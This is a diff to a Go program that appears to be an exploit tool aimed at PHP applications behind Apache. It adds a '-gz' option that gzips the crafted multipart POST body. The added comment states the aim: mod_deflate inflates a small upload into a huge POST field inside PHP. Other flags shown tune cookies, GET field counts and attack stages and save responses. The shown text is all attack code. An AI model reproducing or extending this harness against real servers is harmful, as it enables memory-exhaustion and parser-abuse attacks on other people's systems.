@@ -7,6 +7,8 @@ package main
 
 import (
 	"bufio"
+	"bytes"
+	"compress/gzip"
 	"crypto/tls"
 	"encoding/binary"
 	"flag"
@@ -18,6 +20,24 @@ import (
 	"strings"
 	"time"
 )
+
+// encBody optionally gzips the multipart body and returns the matching
+// Content-Encoding header. Apache's mod_deflate inflates the body, so a small
+// upload still becomes a huge POST field inside PHP.
+func encBody(c config, body string) (string, string) {
+	if !c.gz {
+		return body, ""
+	}
+	var buf bytes.Buffer
+	zw := gzip.NewWriter(&buf)
+	if _, err := zw.Write([]byte(body)); err != nil {
+		return body, ""
+	}
+	if err := zw.Close(); err != nil {
+		return body, ""
+	}
+	return buf.String(), "Content-Encoding: gzip\r\n"
+}
 
 type part struct {
 	name     string
@@ -70,6 +90,7 @@ type config struct {
 	gLen     int
 	query    string
 	ace      string
+	gz       bool
 	dumpDir  string
 	stage    int
 	s2n      int
@@ -303,6 +324,10 @@ func sendReq(c config, conn net.Conn, rw *bufio.ReadWriter, body, boundary, cook
 	}
 	req := "POST " + c.path + c.query + " HTTP/1.1\r\nHost: " +
 		net.JoinHostPort(c.host, fmt.Sprint(c.port)) + "\r\n"
+	eb, ceHdr := encBody(c, body)
+	if ceHdr != "" {
+		req += ceHdr
+	}
 	if c.ace != "" {
 		req += "Accept-Encoding: " + c.ace + "\r\n"
 	}
@@ -310,8 +335,8 @@ func sendReq(c config, conn net.Conn, rw *bufio.ReadWriter, body, boundary, cook
 		req += "Cookie: " + cookie + "\r\n"
 	}
 	req += "Content-Type: multipart/form-data; boundary=" + boundary +
-		"\r\nContent-Length: " + fmt.Sprint(len(body)) +
-		"\r\nConnection: " + ca + "\r\n\r\n" + body
+		"\r\nContent-Length: " + fmt.Sprint(len(eb)) +
+		"\r\nConnection: " + ca + "\r\n\r\n" + eb
 	if _, err := rw.WriteString(req); err != nil {
 		return "", err
 	}
@@ -526,6 +551,7 @@ func main() {
 	flag.StringVar(&c.dumpA, "dumpA", "", "write the last A response here")
 	flag.StringVar(&c.dumpDir, "dumpdir", "", "on a long cookie, save the B response here with the knobs in the filename")
 	flag.StringVar(&c.ace, "ace", "", "Accept-Encoding header on both requests (identity, gzip, ...)")
+	flag.BoolVar(&c.gz, "gz", false, "gzip the multipart body and send Content-Encoding: gzip")
 	flag.IntVar(&c.ncookies, "ncookies", 0, "extra cookies to send alongside PHPSESSID on B")
 	flag.IntVar(&c.cookielen, "cookielen", 10, "length of each extra cookie value on B")
 	flag.IntVar(&c.gCount, "gcount", 0, "GET fields to send on B (parsed before POST)")
